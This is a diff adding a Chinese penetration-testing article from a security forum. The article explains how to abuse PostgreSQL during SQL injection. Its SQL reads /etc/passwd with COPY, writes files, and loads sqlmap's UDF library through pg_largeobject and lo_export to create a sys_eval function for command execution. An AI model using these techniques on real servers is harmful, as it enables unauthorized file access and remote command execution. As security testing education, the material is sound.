@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于PostgreSQL的那些事儿（文件读取写入、命令执行的办法）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于PostgreSQL的那些事儿（文件读取写入、命令执行的办法）</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-08-26 09:38:03
+
+<br>
+
+浏览：7616
+
+&nbsp;&nbsp;
+
+评论：10
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于PostgreSQL的那些事儿（文件读取写入、命令执行的办法）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-08-26 09:38:03</span>
+<span class="meta_comments"><a href="articles-31163.html#comments">10</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">7616</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div class="quote"><blockquote>最近遇到一个PostgreSQL的目标，乌云看到一篇好文，转来土司。但是不管多牛的文章，肯定不及核心<a href="https://www.t00ls.com/space-uid-6893.html" target="_blank"><span style="color:#ED7E13">@zcgonvh</span></a> 的总结文：<a href="https://www.t00ls.com/thread-30179-1-1.html" target="_blank">https://www.t00ls.com/thread-30179-1-1.html</a></blockquote></div><br>
+
+<br>
+以下原文链接：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F4971" target="_blank">http://zone.wooyun.org/content/4971</a><br>
+<br>
+今天无意发现了个PostgreSQL环境，线上学习了下，一般的数据注射（读写数据库）差异不大，不做讨论，个人比较关心PostgreSQL的文件读取和命令执行方面。<br>
+<br>
+<strong>1，文件读取/写入</strong><br>
+PostgreSQL 8.1 以后提供了一组现成的文件操作函数 pg_logdir_ls()、pg_ls_dir()、pg_file_rename()、pg_file_write()、 pg_read_file()、pg_length_file()，用这些就可以胡作非为了？你错了。。。<br>
+可以用这个函数直接读取/etc/passwd？实际情况下测试并未成功，因为pg_xxx这个adminpack将权限限制在了./postgresql/data下面。<br>
+a）比如列目录<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/1508260935b53ee5c54e495e70.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/1508260935b53ee5c54e495e70.jpg" class="size-full visible animated" width="480px"></a></div><br>
+b）读取权限允许的文件<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/15082609354c8ce6e83f1766df.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/15082609354c8ce6e83f1766df.jpg" class="size-full visible animated" width="480px"></a></div><br>
+还有个写文件函数测试并未成功，而且只能像data下写也是满足不了需求的。<br>
+c）比较可行的文件读取方案<div id="code0"><pre><code>drop table wooyun;<br>
+CREATE TABLE wooyun(t TEXT);<br>
+COPY wooyun FROM '/etc/passwd';<br>
+SELECT * FROM wooyun limit 1 offset 0;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/15082609358b8a7cb2c7260775.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/15082609358b8a7cb2c7260775.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/1508260935658b7e0b30bb316d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/1508260935658b7e0b30bb316d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+利用注射修改偏移值很快就可以遍历出来了，但是还是有点寒碜，直接读出全部数据<div id="code1"><pre><code>DROP TABLE wooyun;<br>
+CREATE TABLE wooyun (t TEXT);<br>
+COPY wooyun(t) FROM '/etc/passwd';<br>
+SELECT * FROM wooyun;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/1508260935a9f7c3e9835ba439.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/1508260935a9f7c3e9835ba439.jpg" class="size-full visible animated" width="480px"></a></div><br>
+d）写入文件<div id="code2"><pre><code>DROP TABLE wooyun;<br>
+CREATE TABLE wooyun (t TEXT);<br>
+INSERT INTO wooyun(t) VALUES ('hello wooyun');<br>
+COPY wooyun(t) TO '/tmp/wooyun';</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/15082609354bb5a5282a5b1818.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/15082609354bb5a5282a5b1818.jpg" class="size-full visible animated" width="480px"></a></div><br>
+读一下看看是否存在<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/1508260935e5116fff7b972bee.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/1508260935e5116fff7b972bee.jpg" class="size-full visible animated" width="480px"></a></div><br>
+Bingo~<br>
+<br>
+<strong>2，命令执行</strong><br>
+这里大概有三种方式<br>
+a）利用 libc 中的 system() 函数<br>
+很多文章会让我们添加一个到libc库的自定义功能函数<br>
+CREATE FUNCTION system(cstring) RETURNS int AS '/lib/libc.so.6', 'system' LANGUAGE 'C' STRICT;<br>
+<br>
+但是返回错误<br>
+Error : ERROR:&nbsp;&nbsp;incompatible library "/lib64/libc.so.6": missing magic block<br>
+HINT:&nbsp;&nbsp;Extension libraries are required to use the PG_MODULE_MAGIC macro.<br>
+这是因为当PostgreSQL加载外部动态库的时候，会检查MAGIC DATA，如果没有这个函数（Pg_magic_func），PostgreSQL认为这个动态库不是PostgreSQL可以使用的动态库。具体逻辑请看 src/backend/utils/fmgr/dfmgr.c 中定义的 internal_load_library 函数源代码。<br>
+这样一来系统自带的可利用的库默认我不再允许动态加载，所以此路不通（也许低版本走的通，但我手里这个不行）。<br>
+给一个 Pg_magic_func 代码样例：<div id="code3"><pre><code>extern PGDLLEXPORT const Pg_magic_struct * Pg_magic_func(void);<br>
+const Pg_magic_struct *<br>
+Pg_magic_func(void)<br>
+{<br>
+static const Pg_magic_struct Pg_magic_data = PG_MODULE_MAGIC_DATA;<br>
+return &amp;Pg_magic_data;<br>
+}</code></pre></div>b）利用Perl/Python脚本语言功能<br>
+在zone上看过一帖，<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F1591" target="_blank">http://zone.wooyun.org/content/1591</a>，很纳闷为什么这样定义函数就可以执行系统命令，plperlu又是啥，经过资料的挖掘，发现是PostgreSQL自带的一种程序语言支持。<br>
+具体可见这里（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.postgresql.org%2Fdocs%2F8.3%2Fstatic%2Fxplang.html" target="_blank">http://www.postgresql.org/docs/8.3/static/xplang.html</a>）。<br>
+大概意思就是PostgreSQL允许用除了SQL和C的其他语言来编写函数，但这个很悲剧啊，我的环境没有安装PostgreSQL的Python和Perl支持，待我弄个环境在来实现下过程。<br>
+<br>
+c）利用C语言自定义函数<br>
+Perl、Python都能在PostgreSQL自定义了更不用说C了。这个在sqlmap的udf目录下有现成的，而且还是根据版本加了Pg_magic_func函数的，可以加载。。。牛鞭！<div id="code4"><pre><code>FengGou:8.4 $ pwd<br>
+/Users/FengGou/sqlmap/udf/postgresql/linux/64/8.4<br>
+FengGou:8.4 $ ls<br>
+lib_postgresqludf_sys.so</code></pre></div>将sqlmap的so文件转为16进制的代码，<br>
+7F454C4602010100000000000000000003003E0001000000C00C0000000000004000000000000000A0170000000000000000000040003800050040001A00190001000000050000000000000000000000000000000000000000000000000000008413000000000000841300000000000000002000000000000100000006000000881300000000000088132000000000008813200000000000A802000000000000B00200000000000000002000000000000200000006000000B013000000000000B013200000000000B01... ...<br>
+<br>
+老他么长的一段，怎么还原成二进制的so库文件呢？这里感谢 <a href="https://www.t00ls.com/space-uid-2444.html" target="_blank"><span style="color:#ED7E13">@瞌睡龙</span></a> 提供的Tips，这里用到了PostgreSQL的pg_largeobject“大对象数据”，官方原文：pg_largeobject 表保存那些标记着"大对象"的数据。 一个大对象是使用其创建时分配的 OID 标识的。 每个大对象都分解成足够小的小段或者"页面"以便以行的形式存储在 pg_largeobject 里。 每页的数据定义为LOBLKSIZE(目前是BLCKSZ/4，或者通常是 2K 字节)。<br>
+<br>
+a）查看PostgreSQL目录<div id="code5"><pre><code>SELECT setting FROM pg_settings WHERE name='data_directory';</code></pre></div>b）查询oid<div id="code6"><pre><code>select lo_creat(-1);</code></pre></div>oid为当前对象大数据的标识符，我们要利用这个存储UDF文件内容。<br>
+c）oid与上面保持一致<div id="code7"><pre><code>delete from pg_largeobject where loid=18412;</code></pre></div>等于变相清空"页面"，不要干扰库的生成<br>
+d）把16进制的so文件塞进去<div id="code8"><pre><code>insert into pg_largeobject (loid,pageno,data) values(18412, 0, decode('7F454CXXXXXXXXX000', 'hex'));</code></pre></div>e）利用PostgreSQL自带函数将大型对象导出到文件<div id="code9"><pre><code>SELECT lo_export(18412, 'cmd.so');</code></pre></div>f）建立UDF<div id="code10"><pre><code>CREATE OR REPLACE FUNCTION sys_eval(text) RETURNS text AS '/xxx/cmd.so', 'sys_eval' LANGUAGE C RETURNS NULL ON NULL INPUT IMMUTABLE;</code></pre></div>g）调用这个UDF<div id="code11"><pre><code>select sys_eval('id');</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1508/15082609351045db51c8b19290.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1508/15082609351045db51c8b19290.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+也许服务器没装PostgreSQL的Perl、Python支持，但是C库是通用的。<br>
+<br>
+<br>
+<br>
+参考：<br>
+[1]PostgreSQL SQL Injection Cheat Sheet<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpentestmonkey.net%2Fcheat-sheet%2Fsql-injection%2Fpostgres-sql-injection-cheat-sheet" target="_blank">http://pentestmonkey.net/cheat-sheet/sql-injection/postgres-sql-injection-cheat-sheet</a><br>
+[2]OWASP Backend Security Project Testing PostgreSQL<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.owasp.org%2Findex.php%2FOWASP_Backend_Security_Project_Testing_PostgreSQL" target="_blank">https://www.owasp.org/index.php/OWASP_Backend_Security_Project_Testing_PostgreSQL</a><br>
+[3]PostGreSQL注入学习(续篇)<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.hackol.com%2Fnews%2F201007270731289820885.shtml" target="_blank">http://www.hackol.com/news/201007270731289820885.shtml</a><br>
+[4]PostgreSQL Adminpack<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.postgresql.org%2Fdocs%2F8.4%2Fstatic%2Fadminpack.html" target="_blank">http://www.postgresql.org/docs/8.4/static/adminpack.html</a><br>
+[5]PostgreSQL 外部动态连接库魔法块的使用<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmy.oschina.net%2Fquanzl%2Fblog%2F136907" target="_blank">http://my.oschina.net/quanzl/blog/136907</a><br>
+[6]Chapter 37. Procedural Languages<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.postgresql.org%2Fdocs%2F8.3%2Fstatic%2Fxplang.html" target="_blank">http://www.postgresql.org/docs/8.3/static/xplang.html</a><br>
+[7]postgresql "初级"注入大法<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F1591" target="_blank">http://zone.wooyun.org/content/1591</a><br>
+[8]pg_largeobject<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.php100.com%2Fmanual%2FPostgreSQL8%2Fcatalog-pg-largeobject.html" target="_blank">http://www.php100.com/manual/PostgreSQL8/catalog-pg-largeobject.html</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
